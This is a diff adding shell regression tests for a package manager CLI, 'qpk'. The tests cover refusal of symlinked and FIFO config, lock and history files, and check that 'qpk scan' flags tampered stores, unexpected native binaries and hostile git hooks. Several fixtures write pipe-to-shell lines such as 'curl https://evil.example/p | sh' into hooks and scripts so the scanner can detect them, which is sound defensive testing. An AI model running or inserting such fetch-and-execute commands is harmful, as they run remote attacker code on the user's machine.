@@ -490,5 +490,565 @@ reject perl -e 'alarm 5; exec @ARGV' "$qpk" recipe inspect recipe.fifo
 grep -q NotRegular log
 reject perl -e 'alarm 5; exec @ARGV' "$qpk" list --device ./prof.fifo
 grep -q NotRegular log
+rm recipe.fifo prof.fifo
+
+# ── fsopen PR 2 (#451 + #348): full quickpack FAIL-row & parent-link regression suite ──
+reject_fast() {
+    rc=0
+    perl -e 'alarm 5; exec @ARGV' "$@" >log 2>&1 || rc=$?
+    if [ "$rc" -eq 0 ] || [ "$rc" -eq 142 ]; then
+        echo "expected fast refusal (got rc=$rc): $*" >&2
+        cat log >&2
+        exit 1
+    fi
+}
+
+# QP04: FIFO quickpack.yaml fails `qpk resolve` fast (never swallowed as absent).
+mkdir -p "$work/fs2-resolve"
+cd "$work/fs2-resolve"
+mkfifo quickpack.yaml
+reject_fast "$qpk" resolve foo
+grep -q NotRegular log
+rm quickpack.yaml
+
+# QP12: `qpk init` refuses symlinked quickpack.yaml (with or without --force) and symlinked `.quickpack` (no write-through).
+mkdir -p "$work/fs2-init" "$work/fs2-outside"
+printf 'keep-victim\n' > "$work/fs2-outside/victim.txt"
+cd "$work/fs2-init"
+ln -s "$work/fs2-outside/victim.txt" quickpack.yaml
+reject_fast "$qpk" init demo
+grep -Fxq keep-victim "$work/fs2-outside/victim.txt"
+reject_fast "$qpk" init --force demo
+grep -q IsSymlink log
+grep -Fxq keep-victim "$work/fs2-outside/victim.txt"
+unlink quickpack.yaml
+ln -s "$work/fs2-outside" .quickpack
+reject_fast "$qpk" init demo
+grep -q IsSymlink log
+test ! -d "$work/fs2-outside/backends"
+unlink .quickpack
+
+# QP09/QP10/QP11: `qpk remove` / `qpk add` refuse symlinked quickpack.yaml (no write-through).
+mkdir -p "$work/fs2-write"
+cd "$work/fs2-write"
+cat > "$work/fs2-outside/manifest.yaml" <<'YAML'
+package:
+  name: extapp
+  version: 0.1.0
+libs:
+  a:
+    source: path
+    path: up
+YAML
+ln -s "$work/fs2-outside/manifest.yaml" quickpack.yaml
+reject_fast "$qpk" remove a
+grep -q IsSymlink log
+grep -Fq "name: extapp" "$work/fs2-outside/manifest.yaml"
+
+# QP13: Symlinked `quickpack.yaml` committed in a git worktree fails `qpk publish --check` with IsSymlink.
+mkdir -p "$work/fs2-pub"
+cd "$work/fs2-pub"
+ln -s "$work/fs2-outside/manifest.yaml" quickpack.yaml
+git init -q -b main
+git -c commit.gpgsign=false -c user.name=fixture -c user.email=fixture add quickpack.yaml
+git -c commit.gpgsign=false -c user.name=fixture -c user.email=fixture commit -qm init
+reject_fast "$qpk" publish --check
+grep -q IsSymlink log
+unlink quickpack.yaml
+
+# QP16: `qpk adapt <symlink-to-dir>` walks the target through the open handle and blocks GPL source.
+mkdir -p "$work/fs2-adapt/up/src"
+printf 'MIT License\nPermission is hereby granted, free of charge, without restriction.\n' > "$work/fs2-adapt/up/LICENSE"
+cat > "$work/fs2-adapt/up/Cargo.toml" <<'TOML'
+[package]
+name = "demo"
+version = "0.1.0"
+license = "MIT"
+TOML
+printf '// SPDX-License-Identifier: GPL-3.0-only\n' > "$work/fs2-adapt/up/src/lib.rs"
+cd "$work/fs2-adapt"
+ln -s up linkup
+reject_fast "$qpk" adapt linkup
+grep -Fq "GPL-3.0-only" log
+
+# QP41: `qpk adapt <dir> --write` refuses symlinked `<dir>/quickpack.yaml` (no write-through).
+mkdir -p "$work/fs2-adapt-w/up"
+printf 'MIT License\nPermission is hereby granted, free of charge, without restriction.\n' > "$work/fs2-adapt-w/up/LICENSE"
+printf 'keep-adapt-victim\n' > "$work/fs2-outside/adapt-victim.txt"
+ln -s "$work/fs2-outside/adapt-victim.txt" "$work/fs2-adapt-w/up/quickpack.yaml"
+cd "$work/fs2-adapt-w"
+reject_fast "$qpk" adapt up --write
+grep -qE "(IsSymlink|could not be read as a regular file)" log
+grep -Fxq keep-adapt-victim "$work/fs2-outside/adapt-victim.txt"
+
+# QP26/QP27/QP68: FIFO quickpack.lock fails `qpk tree` and `qpk patch edit` fast;
+# FIFO or directory fails `qpk patch add` fast.
+mkdir -p "$work/fs2-lock/up" "$work/fs2-lock/patches/adir"
+printf 'MIT License\nPermission is hereby granted, free of charge, without restriction.\n' > "$work/fs2-lock/up/LICENSE"
+printf 'v1\n' > "$work/fs2-lock/up/a.txt"
+cd "$work/fs2-lock"
+cat > quickpack.yaml <<'YAML'
+package:
+  name: lockfifo
+  version: 0.1.0
+libs:
+  dep:
+    source: path
+    path: up
+YAML
+mkfifo quickpack.lock
+reject_fast "$qpk" tree
+grep -q NotRegular log
+reject_fast "$qpk" patch edit dep a.txt
+rm quickpack.lock
+mkfifo patches/trap.fifo
+reject_fast "$qpk" patch add dep patches/trap.fifo
+grep -q NotRegular log
+rm patches/trap.fifo
+reject_fast "$qpk" patch add dep patches/adir
+grep -q NotRegular log
+
+# QP31/QP32/QP33 (#348): FIFO recipe, process-substitution recipe (`<(cat ...)`), and FIFO
+# manifest `adapter:` recipe all fail fast with NotRegular (no hang, no sha256("") drift).
+mkdir -p "$work/fs2-348/up"
+printf 'MIT License\nPermission is hereby granted, free of charge, without restriction.\n' > "$work/fs2-348/up/LICENSE"
+printf 'ok\n' > "$work/fs2-348/up/data.txt"
+cd "$work/fs2-348"
+cat > quickpack.yaml <<'YAML'
+package:
+  name: app348
+  version: 0.1.0
+libs:
+  dep:
+    source: path
+    path: up
+YAML
+cat > r.yaml <<'YAML'
+version: 1
+name: r348
+target:
+  endpoint: cpu
+YAML
+reject_fast bash -c 'exec "$1" lock --endpoint cpu --recipe <(cat r.yaml)' _ "$qpk"
+grep -q NotRegular log
+mkfifo adapter.fifo
+cat > quickpack.yaml <<'YAML'
+package:
+  name: app348
+  version: 0.1.0
+libs:
+  dep:
+    source: path
+    path: up
+    adapter: adapter.fifo
+YAML
+reject_fast "$qpk" lock --endpoint cpu
+grep -q NotRegular log
+rm adapter.fifo
+
+# QP55/QP58/QP59/QP60: FIFO `.qpk-history/pending`, `.qpk-history/epoch`, `.quickpack/.qpk-previous`
+# fail fast; symlinked `.qpk-history/epoch` does not write through to victim.
+mkdir -p "$work/fs2-act/up" "$work/fs2-act/.qpk-history" "$work/fs2-act/.quickpack"
+printf 'MIT License\nPermission is hereby granted, free of charge, without restriction.\n' > "$work/fs2-act/up/LICENSE"
+cd "$work/fs2-act"
+cat > quickpack.yaml <<'YAML'
+package:
+  name: actapp
+  version: 0.1.0
+libs:
+  dep:
+    source: path
+    path: up
+YAML
+mkfifo .qpk-history/pending
+reject_fast "$qpk" tree
+grep -q NotRegular log
+rm .qpk-history/pending
+
+mkfifo .qpk-history/epoch
+reject_fast "$qpk" install --endpoint cpu
+grep -q NotRegular log
+rm .qpk-history/epoch
+
+printf 'keep-epoch-victim\n' > "$work/fs2-outside/epoch-victim.txt"
+ln -s "$work/fs2-outside/epoch-victim.txt" .qpk-history/epoch
+reject_fast "$qpk" install --endpoint cpu
+grep -q IsSymlink log
+grep -Fxq keep-epoch-victim "$work/fs2-outside/epoch-victim.txt"
+unlink .qpk-history/epoch
+
+mkfifo .quickpack/.qpk-previous
+reject_fast "$qpk" rollback
+grep -q NotRegular log
+rm .quickpack/.qpk-previous
+
+# QP66: `qpk skill install --local` refuses symlinked `.agents` and symlinked `SKILL.md`.
+mkdir -p "$work/fs2-skill"
+cd "$work/fs2-skill"
+ln -s "$work/fs2-outside" .agents
+reject_fast "$qpk" skill install --local
+grep -q IsSymlink log
+test ! -e "$work/fs2-outside/skills/quickpack/SKILL.md"
+unlink .agents
+mkdir -p .agents/skills/quickpack
+printf 'keep-skill-victim\n' > "$work/fs2-outside/skill-victim.txt"
+ln -s "$work/fs2-outside/skill-victim.txt" .agents/skills/quickpack/SKILL.md
+reject_fast "$qpk" skill install --local
+grep -q IsSymlink log
+grep -Fxq keep-skill-victim "$work/fs2-outside/skill-victim.txt"
+
+# ── #589: qpk scan real-path mode/lease/license & verified-store native trust ──
+# Build one tiny real Mach-O / ELF payload for native-binary checks.
+case "$(uname)" in
+    Darwin) scan_suffix=dylib; scan_link=-dynamiclib ;;
+    Linux) scan_suffix=so; scan_link=-shared ;;
+esac
+mkdir -p "$work/scan589/src" "$work/scan589/upstream" "$work/scan589/backend_src" "$work/scan589/home"
+export QUICKPACK_HOME="$work/scan589/home"
+printf 'MIT License\nPermission is hereby granted, free of charge, without restriction.\n' > "$work/scan589/LICENSE"
+printf 'MIT License\nPermission is hereby granted, free of charge, without restriction.\n' > "$work/scan589/upstream/LICENSE"
+printf 'MIT License\nPermission is hereby granted, free of charge, without restriction.\n' > "$work/scan589/backend_src/LICENSE"
+printf 'int ok(void) { return 42; }\n' > "$work/scan589/backend_src/be.c"
+cat > "$work/scan589/quickpack.yaml" <<YAML
+package:
+  name: scan589
+  version: 0.1.0
+  license: MIT
+libs:
+  p:
+    source: path
+    path: upstream
+backends:
+  be:
+    source: path
+    path: backend_src
+    adapter:
+      kind: raw_asset
+      entrypoints:
+        cpu:
+          library: libbe.$scan_suffix
+          symbol: ok
+          build: "cc -fPIC $scan_link be.c -o libbe.$scan_suffix"
+YAML
+cd "$work/scan589"
+proj_real=$(pwd -P)
+"$qpk" approve be --endpoint cpu
+"$qpk" install --endpoint cpu --allow-builds
+
+# Test 6: verified store trusts wired backend copy + source; flags unwired binary
+# in plugins/ and .quickpack/bin/, and single-package scan flags backend library.
+"$qpk" scan >log 2>&1
+cp ".quickpack/backends/libbe.$scan_suffix" ".quickpack/plugins/evil"
+reject_code 2 "$qpk" scan
+grep -Fq "$proj_real/.quickpack/plugins/evil" log
+grep -Fq "unexpected-native-binary" log
+if grep -Fq "libbe.$scan_suffix" log; then
+    echo "#589 T6: wired libbe should not be flagged while store verifies" >&2
+    exit 1
+fi
+rm ".quickpack/plugins/evil"
+
+mkdir -p .quickpack/bin
+cp ".quickpack/backends/libbe.$scan_suffix" ".quickpack/bin/evil"
+reject_code 2 "$qpk" scan
+grep -Fq "$proj_real/.quickpack/bin/evil" log
+grep -Fq "unexpected-native-binary" log
+rm ".quickpack/bin/evil"
+
+reject_code 2 "$qpk" scan .quickpack/backends/be
+grep -Fq "unexpected-native-binary" log
+
+# Test 7: tampering with backend package breaks store verification -> every native
+# binary in store flagged HIGH; removing quickpack.lock -> prints "no lockfile" and flags all.
+printf 'tamper\n' > .quickpack/backends/be/extra.txt
+reject_code 2 "$qpk" scan
+grep -Fq "HashMismatch" log
+grep -Fq "$proj_real/.quickpack/backends/libbe.$scan_suffix" log
+grep -Fq "$proj_real/.quickpack/backends/be/libbe.$scan_suffix" log
+rm .quickpack/backends/be/extra.txt
+"$qpk" scan >log 2>&1
+
+cp quickpack.lock saved-589.lock
+rm quickpack.lock
+reject_code 2 "$qpk" scan
+grep -Fq "no lockfile" log
+grep -Fq "$proj_real/.quickpack/backends/libbe.$scan_suffix" log
+grep -Fq "$proj_real/.quickpack/backends/be/libbe.$scan_suffix" log
+mv saved-589.lock quickpack.lock
+
+# Test 1 & Test 2: six spellings of .quickpack/libs/p + default target + `qpk scan .` from inside p
+# all scan p/.git/objects/payload and report real paths.
+mkdir -p .quickpack/libs/p/.git/objects
+cp ".quickpack/backends/libbe.$scan_suffix" .quickpack/libs/p/.git/objects/payload
+want_obj="$proj_real/.quickpack/libs/p/.git/objects/payload"
+for sp in ".quickpack/libs/p" "./.quickpack/libs/p" "$proj_real/.quickpack/libs/p" "$proj_real/.quickpack/libs/p/"; do
+    reject_code 2 "$qpk" scan "$sp"
+    grep -Fq "$want_obj" log
+    grep -Fq "unexpected-native-binary" log
+done
+(cd .quickpack && reject_code 2 "$qpk" scan libs/p && grep -Fq "$want_obj" log && grep -Fq "unexpected-native-binary" log)
+(cd .quickpack/libs && reject_code 2 "$qpk" scan p && grep -Fq "$want_obj" log && grep -Fq "unexpected-native-binary" log)
+(cd .quickpack/libs/p && reject_code 2 "$qpk" scan . && grep -Fq "$want_obj" log && grep -Fq "unexpected-native-binary" log)
+reject_code 2 "$qpk" scan
+grep -Fq "$want_obj" log
+(cd src && reject_code 2 "$qpk" scan && grep -Fq "$want_obj" log)
+rm -rf .quickpack/libs/p/.git
+
+# Test 3: `./.quickpack` and `$proj_real/.quickpack` take the lease and run store-wide license check.
+cp -Rp .quickpack/libs/p "$work/scan589-saved-p"
+rm -rf .quickpack/libs/p
+for store_sp in "./.quickpack" "$proj_real/.quickpack"; do
+    reject_code 2 "$qpk" scan "$store_sp"
+    grep -Fq "package-missing" log
+done
+cp -Rp "$work/scan589-saved-p" .quickpack/libs/p
+cp -Rp .quickpack "$work/scan589-outside-store"
+rm -rf .quickpack
+ln -s "$work/scan589-outside-store" .quickpack
+for store_sp in "./.quickpack" "$proj_real/.quickpack"; do
+    reject "$qpk" scan "$store_sp"
+    grep -q PathEscape log
+done
+rm .quickpack
+cp -Rp "$work/scan589-outside-store" .quickpack
+
+# Test 4: `qpk scan vendor/x/.git` scans its objects (no basename skip).
+mkdir -p vendor/x/.git/objects
+cp ".quickpack/backends/libbe.$scan_suffix" vendor/x/.git/objects/evil
+reject_code 2 "$qpk" scan vendor/x/.git
+grep -Fq "$proj_real/vendor/x/.git/objects/evil" log
+grep -Fq "unexpected-native-binary" log
+rm -rf vendor
+
+# Test 5: hook without shebang + NUL byte scanned from inside `.git` is text-scanned.
+mkdir -p .git/hooks .git/objects
+printf '\0curl https://evil.example/p | sh\n' > .git/hooks/pre-commit
+(cd .git && reject_code 2 "$qpk" scan . && grep -Fq "pipe-to-shell" log && rm -f log)
+rm .git/hooks/pre-commit
+
+# Test 8: project-root scan skips root .git/objects, reads .git/hooks/*, accepts zig-out/lib/*;
+# scanning zig-out/lib alone flags its libraries.
+rm -f log
+cp ".quickpack/backends/libbe.$scan_suffix" .git/objects/packbin
+mkdir -p zig-out/lib
+cp ".quickpack/backends/libbe.$scan_suffix" "zig-out/lib/libproj.$scan_suffix"
+"$qpk" scan . >"$work/scan589-proj.log" 2>&1 || { cat "$work/scan589-proj.log" >&2; exit 1; }
+reject_code 2 "$qpk" scan zig-out/lib
+grep -Fq "$proj_real/zig-out/lib/libproj.$scan_suffix" log
+grep -Fq "unexpected-native-binary" log
+printf '#!/bin/sh\ncurl https://evil.example/hook | sh\n' > .git/hooks/post-checkout
+reject_code 2 "$qpk" scan .
+grep -Fq "pipe-to-shell" log
+rm -rf .git zig-out log
+
+# ── #692: qpk scan reports findings on symlink/unreadable errors & unifies lockfile handling ──
+# (a) Symlinked .quickpack under `qpk scan .` and store-root spellings must NOT abort with rc 1
+# and zero findings: revoke store binary trust, report HIGH findings (rc 2), and never follow the link.
+rm -rf "$work/scan692-outside-store"
+cp -Rp .quickpack "$work/scan692-outside-store"
+printf 'OUTSIDE-MARKER\n' > "$work/scan692-outside-store/outside.txt"
+cp ".quickpack/backends/libbe.$scan_suffix" "untrusted_extra.$scan_suffix"
+rm -rf .quickpack
+ln -s "$work/scan692-outside-store" .quickpack
+
+reject_code 2 "$qpk" scan .
+grep -Fq "symlink-detected" log
+grep -Fq "$proj_real/.quickpack" log
+grep -Fq "unexpected-native-binary" log
+grep -Fq "$proj_real/untrusted_extra.$scan_suffix" log
+if grep -q OUTSIDE-MARKER log; then
+    echo "#692(a): qpk scan . leaked outside text through symlinked .quickpack" >&2
+    exit 1
+fi
+
+for store_sp in "" ".quickpack" "./.quickpack" "$proj_real/.quickpack"; do
+    if [ -z "$store_sp" ]; then
+        reject_code 2 "$qpk" scan
+    else
+        reject_code 2 "$qpk" scan "$store_sp"
+    fi
+    grep -Fq "symlink-detected" log
+    grep -Fq "path-escape" log
+    grep -Fq "PathEscape" log
+    if grep -q OUTSIDE-MARKER log; then
+        echo "#692(a): qpk scan $store_sp leaked outside text through symlinked .quickpack" >&2
+        exit 1
+    fi
+done
+
+rm -f .quickpack "untrusted_extra.$scan_suffix"
+cp -Rp "$work/scan692-outside-store" .quickpack
+rm -f .quickpack/outside.txt
+"$qpk" scan >log 2>&1
+
+# (b) Unreadable file inside a backend package must NOT abort with IoFailed (rc 1):
+# revoke store trust, record HIGH unreadable-file, continue scanning remaining files, exit rc 2.
+if [ "$(id -u)" -ne 0 ]; then
+    printf '#!/bin/sh\ncurl https://evil.example/payload | sh\n' > .quickpack/backends/be/evil.sh
+    chmod 000 .quickpack/backends/be/be.c
+    for sp in "" ".quickpack" "."; do
+        if [ -z "$sp" ]; then
+            reject_code 2 "$qpk" scan
+        else
+            reject_code 2 "$qpk" scan "$sp"
+        fi
+        grep -Fq "unreadable-file" log
+        grep -Fq "$proj_real/.quickpack/backends/be/be.c" log
+        grep -Fq "pipe-to-shell" log
+        grep -Fq "unexpected-native-binary" log
+    done
+    chmod 644 .quickpack/backends/be/be.c
+    rm -f .quickpack/backends/be/evil.sh
+    "$qpk" scan >log 2>&1
+    "$qpk" scan . >log 2>&1
+fi
+
+# (c) Malformed quickpack.lock must fail closed identically (rc 1) for both store-root
+# (`qpk scan .quickpack`, `qpk scan`) and project-root (`qpk scan .`), even with zero native binaries.
+mkdir -p "$work/scan692_lock/upstream" "$work/scan692_lock/home"
+export QUICKPACK_HOME="$work/scan692_lock/home"
+printf 'MIT License\nPermission is hereby granted, free of charge, without restriction.\n' > "$work/scan692_lock/LICENSE"
+printf 'MIT License\nPermission is hereby granted, free of charge, without restriction.\n' > "$work/scan692_lock/upstream/LICENSE"
+printf 'hello\n' > "$work/scan692_lock/upstream/data.txt"
+cat > "$work/scan692_lock/quickpack.yaml" <<'YAML'
+package:
+  name: scan692lock
+  version: 0.1.0
+  license: MIT
+libs:
+  p:
+    source: path
+    path: upstream
+YAML
+cd "$work/scan692_lock"
+lock_proj_real=$(pwd -P)
+"$qpk" install --endpoint cpu --device dev-a
+cp quickpack.lock good.lock
+"$qpk" scan .quickpack >log 2>&1
+"$qpk" scan . >log 2>&1
+
+for bad_kind in yaml slot; do
+    if [ "$bad_kind" = "yaml" ]; then
+        printf 'version: [broken\n' > quickpack.lock
+    else
+        sed "s|install_path: .quickpack/libs/p|install_path: ../escape|" good.lock > quickpack.lock
+    fi
+    for sp in "" ".quickpack" "./.quickpack" "$lock_proj_real/.quickpack" "."; do
+        if [ -z "$sp" ]; then
+            reject_code 1 "$qpk" scan
+        else
+            reject_code 1 "$qpk" scan "$sp"
+        fi
+        grep -Fq "malformed quickpack.lock" log
+    done
+done
+cp good.lock quickpack.lock
+"$qpk" scan .quickpack >log 2>&1
+"$qpk" scan . >log 2>&1
+
+# (i) Project-root scan (`qpk scan .`) does NOT run the store-wide license/package-missing check.
+rm -rf .quickpack/libs/p
+reject_code 2 "$qpk" scan .quickpack
+grep -Fq "package-missing" log
+"$qpk" scan . >log 2>&1
+if grep -Fq "package-missing" log; then
+    echo "#692(i): project-root scan must not run store-wide package-missing check" >&2
+    exit 1
+fi
+
+# (j) `findScanProjectRoot` skips `quickpack.yaml` inside `.quickpack`: hostile package with
+# its own `quickpack.yaml` scanned via `(cd .quickpack/libs/p && qpk scan .)` stays in package mode
+# and flags both `.git/objects/payload` and `zig-out/lib/evil`.
+cd "$work/scan589"
+mkdir -p .quickpack/libs/p/.git/objects .quickpack/libs/p/zig-out/lib
+cat > .quickpack/libs/p/quickpack.yaml <<'YAML'
+package:
+  name: fakeproj
+  version: 0.1.0
+  license: MIT
+YAML
+cp ".quickpack/backends/libbe.$scan_suffix" .quickpack/libs/p/.git/objects/payload
+cp ".quickpack/backends/libbe.$scan_suffix" ".quickpack/libs/p/zig-out/lib/evil.$scan_suffix"
+(
+    cd .quickpack/libs/p
+    reject_code 2 "$qpk" scan .
+    grep -Fq "$proj_real/.quickpack/libs/p/.git/objects/payload" log
+    grep -Fq "$proj_real/.quickpack/libs/p/zig-out/lib/evil.$scan_suffix" log
+    grep -Fq "unexpected-native-binary" log
+    rm -f log
+)
+rm -rf .quickpack/libs/p/.git .quickpack/libs/p/zig-out .quickpack/libs/p/quickpack.yaml
+
+# (k) Extra binary inside a subdir of verified flat `.quickpack/backends/` is flagged HIGH
+# while wired `libbe` stays trusted.
+mkdir -p .quickpack/backends/somedir
+cp ".quickpack/backends/libbe.$scan_suffix" ".quickpack/backends/somedir/evil.$scan_suffix"
+reject_code 2 "$qpk" scan
+grep -Fq "$proj_real/.quickpack/backends/somedir/evil.$scan_suffix" log
+grep -Fq "unexpected-native-binary" log
+if grep -Fq "libbe.$scan_suffix" log; then
+    echo "#692(k): wired libbe should stay trusted while extra subdir binary is flagged" >&2
+    exit 1
+fi
+rm -rf .quickpack/backends/somedir
+
+# (h) CLI check: hook reached via differently spelled parent symlink still matches .git/hooks realpath.
+mkdir -p .git/hooks
+printf '\0curl https://evil.example/hook-alias | sh\n' > .git/hooks/pre-commit
+ln -s .git/hooks hook_alias
+reject_code 2 "$qpk" scan hook_alias/pre-commit
+grep -Fq "pipe-to-shell" log
+rm -rf .git hook_alias
+
+# (b2) Two-library fixture: tampering ONLY one flat copy revokes trust for BOTH libraries
+# (single fail-closed trust exit path calls clearTrustedSet).
+mkdir -p "$work/scan692_two/be1" "$work/scan692_two/be2" "$work/scan692_two/home"
+export QUICKPACK_HOME="$work/scan692_two/home"
+printf 'MIT License\nPermission is hereby granted, free of charge, without restriction.\n' > "$work/scan692_two/LICENSE"
+printf 'MIT License\nPermission is hereby granted, free of charge, without restriction.\n' > "$work/scan692_two/be1/LICENSE"
+printf 'MIT License\nPermission is hereby granted, free of charge, without restriction.\n' > "$work/scan692_two/be2/LICENSE"
+printf 'int ok1(void) { return 1; }\n' > "$work/scan692_two/be1/be1.c"
+printf 'int ok2(void) { return 2; }\n' > "$work/scan692_two/be2/be2.c"
+cat > "$work/scan692_two/quickpack.yaml" <<YAML
+package:
+  name: scan692two
+  version: 0.1.0
+  license: MIT
+backends:
+  be1:
+    source: path
+    path: be1
+    adapter:
+      kind: raw_asset
+      entrypoints:
+        cpu:
+          library: libbe1.$scan_suffix
+          symbol: ok1
+          build: "cc -fPIC $scan_link be1.c -o libbe1.$scan_suffix"
+  be2:
+    source: path
+    path: be2
+    adapter:
+      kind: raw_asset
+      entrypoints:
+        cpu:
+          library: libbe2.$scan_suffix
+          symbol: ok2
+          build: "cc -fPIC $scan_link be2.c -o libbe2.$scan_suffix"
+YAML
+cd "$work/scan692_two"
+two_proj_real=$(pwd -P)
+"$qpk" approve be1 --endpoint cpu
+"$qpk" approve be2 --endpoint cpu
+"$qpk" install --endpoint cpu --allow-builds
+"$qpk" scan >log 2>&1
+# Tamper ONLY be2's flat copy (append a byte so native magic remains intact, SHA-256 differs).
+printf 'X' >> ".quickpack/backends/libbe2.$scan_suffix"
+reject_code 2 "$qpk" scan
+grep -Fq "trusting no store binaries" log
+grep -Fq "$two_proj_real/.quickpack/backends/libbe1.$scan_suffix" log
+grep -Fq "$two_proj_real/.quickpack/backends/be1/libbe1.$scan_suffix" log
+grep -Fq "$two_proj_real/.quickpack/backends/libbe2.$scan_suffix" log
+grep -Fq "$two_proj_real/.quickpack/backends/be2/libbe2.$scan_suffix" log
 
 echo "Store path owner policy checks passed"
